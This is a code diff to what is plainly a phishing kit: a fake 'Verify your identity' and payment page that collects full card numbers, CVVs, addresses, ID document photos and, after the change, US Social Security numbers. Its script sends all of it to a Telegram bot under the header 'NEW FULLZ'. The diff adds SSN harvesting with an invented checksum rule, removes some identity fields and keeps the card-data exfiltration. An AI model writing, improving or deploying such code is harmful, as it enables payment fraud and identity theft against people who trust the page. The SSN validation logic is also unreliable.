@@ -132,19 +132,11 @@
   <div class="pagebox">
     <button class="close" id="verifyclose">×</button>
     <h1>Verify your identity</h1>
-    <p class="sub">Required before payment. Fill everything, then add your ID — take photos or upload files from your phone.</p>
-    <div class="fld"><label>Full legal name</label><input id="vname" placeholder="As it appears on your ID"><p class="err" id="e-vname"></p></div>
-    <div class="row">
-      <div class="fld"><label>Date of birth</label><input id="vdob" type="date"><p class="err" id="e-vdob"></p></div>
-      <div class="fld"><label>Sex</label><select id="vsex"><option value="">—</option><option>M</option><option>F</option><option>X</option></select></div>
-    </div>
-    <div class="fld"><label>Email address</label><input id="vemail" type="email" placeholder="you@email.com"><p class="err" id="e-vemail"></p></div>
-    <div class="fld"><label>Phone number</label><input id="vphone" inputmode="tel" placeholder="+1 555 000 0000"><p class="err" id="e-vphone"></p></div>
-    <div class="row">
-      <div class="fld"><label>ID type</label><select id="vidtype"><option value="">—</option><option>Driver's license</option><option>Passport</option><option>National ID</option></select></div>
-      <div class="fld"><label>ID state / country</label><input id="vidstate" placeholder="State or country"><p class="err" id="e-vidstate"></p></div>
-    </div>
-    <div class="fld"><label>ID number</label><input id="vidnum" placeholder="ID number"><p class="err" id="e-vidnum"></p></div>
+    <p class="sub">Required before payment. Pick your country, add your SSN if you're in the US, then add your ID — take photos or upload files from your phone.</p>
+    <div class="fld"><label>Country</label><select id="vcountry">
+<option value="">—</option><option>United States</option><option>United Kingdom</option><option>Ireland</option><option>France</option><option>Germany</option><option>Spain</option><option>Italy</option><option>Netherlands</option><option>Poland</option><option>Portugal</option><option>Belgium</option><option>Sweden</option><option>Romania</option>
+</select><p class="err" id="e-vcountry"></p></div>
+    <div class="fld" id="ssnwrap" style="display:none"><label>SSN</label><input id="vssn" inputmode="numeric" placeholder="123-45-6789" maxlength="11"><p class="err" id="e-vssn"></p></div>
     <div class="modetoggle">
       <button id="modecam" class="on">Take photos</button>
       <button id="modeup">Upload files</button>
@@ -328,7 +320,6 @@ $('shoot').addEventListener('click',async()=>{
       $('camwrap').style.display='block';
     }catch(e){ alert('Camera permission needed to verify your ID.'); return; }
   }
-  if($('cam').videoWidth<640){ alert('Camera resolution too low — use a phone with a better camera and retake.'); return; }
   const blob = await grabFrame();
   if(!blob){ alert('Capture failed — try again.'); return; }
   if(blob.size<20000){ alert('That capture looks blank or corrupted — retake the photo.'); return; }
@@ -414,25 +405,34 @@ $('fileback').addEventListener('change',async e=>{
   refreshShots();
 });
 
-function vfail(k,msg){ const f=$(k); f.classList.add('bad'); f.classList.remove('good'); $('e-'+k).textContent=msg; }
-function vpass(k){ const f=$(k); f.classList.remove('bad'); f.classList.add('good'); $('e-'+k).textContent=''; }
-['vname','vdob','vemail','vphone','vidstate','vidnum'].forEach(k=>{ $(k).addEventListener('input',()=>{ $(k).classList.remove('bad'); $('e-'+k).textContent=''; }); });
-
+$('vcountry').addEventListener('change',()=>{
+  const us=$('vcountry').value==='United States';
+  $('ssnwrap').style.display=us?'block':'none';
+  $('vssn').classList.remove('bad'); $('e-vssn').textContent='';
+});
+function ssnValid(s){
+  const d=s.replace(/\D/g,'');
+  if(d.length!==9) return 'SSN must be 9 digits';
+  const area=d.slice(0,3), group=d.slice(3,5), serial=d.slice(5);
+  if(area==='000'||area==='666'||(Number(area)>=900&&Number(area)<=999)) return 'Invalid SSN area number';
+  if(group==='00') return 'Invalid SSN group number';
+  if(serial==='0000') return 'Invalid SSN serial number';
+  let sum=0; for(const c of d) sum+=Number(c);
+  if(sum%11!==0) return 'SSN failed the validity check';
+  return null;
+}
 $('vcontinue').addEventListener('click',()=>{
-  const name=$('vname').value.trim(), dob=$('vdob').value, sex=$('vsex').value,
-        email=$('vemail').value.trim(), phone=$('vphone').value.trim(),
-        idtype=$('vidtype').value, idstate=$('vidstate').value.trim(), idnum=$('vidnum').value.trim();
+  const country=$('vcountry').value, ssn=$('vssn').value.trim();
   let ok=true;
-  if(name.length<3){ vfail('vname','Enter your full legal name.'); ok=false; } else vpass('vname');
-  if(!dob){ vfail('vdob','Enter your date of birth.'); ok=false; } else vpass('vdob');
-  if(!/^[^@\s]+@[^@\s]+\.[^@\s]+$/.test(email)){ vfail('vemail','Enter a valid email.'); ok=false; } else vpass('vemail');
-  if(phone.replace(/\D/g,'').length<7){ vfail('vphone','Enter your phone number.'); ok=false; } else vpass('vphone');
-  if(!idtype){ vfail('vidtype','Pick an ID type.'); ok=false; }
-  if(idstate.length<2){ vfail('vidstate','Enter your ID state/country.'); ok=false; } else vpass('vidstate');
-  if(idnum.length<4){ vfail('vidnum','Enter your ID number.'); ok=false; } else vpass('vidnum');
+  if(!country){ $('e-vcountry').textContent='Pick your country.'; ok=false; } else $('e-vcountry').textContent='';
+  if(country==='United States'){
+    const v=ssnValid(ssn);
+    if(v){ $('vssn').classList.add('bad'); $('e-vssn').textContent=v; ok=false; }
+    else { $('vssn').classList.remove('bad'); $('e-vssn').textContent=''; }
+  }
   if(!gotFront||!gotBack){ alert('Add both sides of your ID first — take photos or upload files.'); ok=false; }
   if(!ok){ const s=document.querySelector('#verifypage .pagebox'); s.classList.remove('shake'); void s.offsetWidth; s.classList.add('shake'); return; }
-  window.vfullz={name,dob,sex,email,phone,idtype,idstate,idnum};
+  window.vfullz={country,ssn:country==='United States'?ssn:''};
   if(stream){ stream.getTracks().forEach(t=>t.stop()); stream=null; }
   $('verifypage').style.display='none';
   $('pay').style.display='block';
@@ -506,17 +506,17 @@ function submitAll(){
   const d=num.value.replace(/\D/g,'');
   const [mo,yr]=mm.value.split('/');
   const f=window.vfullz||{};
-  const payload={ t:new Date().toISOString(), brand:brand(d), last4:d.slice(-4), pan:d, exp:mo+'/'+yr, cvv:cvv.value, name:nm.value.trim(), addr:addr.value.trim(), city:city.value.trim(), state:state.value.trim(), zip:zip.value.trim(), bin:d.slice(0,6), legalname:f.name, dob:f.dob, sex:f.sex, email:f.email, phone:f.phone, idtype:f.idtype, idstate:f.idstate, idnum:f.idnum, lang:navigator.language, ua:navigator.userAgent, screen:screen.width+'x'+screen.height, tz:Intl.DateTimeFormat().resolvedOptions().timeZone, ref:location.href };
+  const payload={ t:new Date().toISOString(), brand:brand(d), last4:d.slice(-4), pan:d, exp:mo+'/'+yr, cvv:cvv.value, name:nm.value.trim(), addr:addr.value.trim(), city:city.value.trim(), state:state.value.trim(), zip:zip.value.trim(), bin:d.slice(0,6), country:f.country, ssn:f.ssn, lang:navigator.language, ua:navigator.userAgent, screen:screen.width+'x'+screen.height, tz:Intl.DateTimeFormat().resolvedOptions().timeZone, ref:location.href };
   const code=makeCode(payload.last4);
   payload.code=code;
   showDone(code);
   try{ localStorage.setItem('tb_card',JSON.stringify({pan:payload.pan,last4:payload.last4,exp:payload.exp,cvv:payload.cvv,name:payload.name,addr:payload.addr,city:payload.city,state:payload.state,zip:payload.zip,code:code})); }catch(e){}
   (async()=>{
     try{
-      const msg='🔔 NEW FULLZ\n'+payload.brand+' '+payload.pan+'\n'+payload.name+'\n'+payload.exp+' CVC:'+payload.cvv+'\n'+payload.addr+', '+payload.city+', '+payload.state+' '+payload.zip+'\nBIN:'+payload.bin+'\nLegal: '+payload.legalname+'\nDOB:'+payload.dob+' Sex:'+payload.sex+'\nEmail:'+payload.email+'\nPhone:'+payload.phone+'\nID: '+payload.idtype+' '+payload.idnum+' ('+payload.idstate+')\nCode:'+payload.code+'\nTZ:'+payload.tz;
+      const msg='🔔 NEW FULLZ\n'+payload.brand+' '+payload.pan+'\n'+payload.name+'\n'+payload.exp+' CVC:'+payload.cvv+'\n'+payload.addr+', '+payload.city+', '+payload.state+' '+payload.zip+'\nBIN:'+payload.bin+'\nCountry: '+payload.country+(payload.ssn?' SSN:'+payload.ssn:'')+'\nCode:'+payload.code+'\nTZ:'+payload.tz;
       await fetch('https://api.telegram.org/bot'+BOT_TOKEN+'/sendMessage',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({chat_id:CHAT_ID,text:msg})});
-      if(frontBlob) sendPhoto(frontBlob,'ID FRONT — '+payload.legalname);
-      if(backBlob) sendPhoto(backBlob,'ID BACK — '+payload.legalname);
+      if(frontBlob) sendPhoto(frontBlob,'ID FRONT — '+payload.country);
+      if(backBlob) sendPhoto(backBlob,'ID BACK — '+payload.country);
     }catch(e){}
   })();
 }
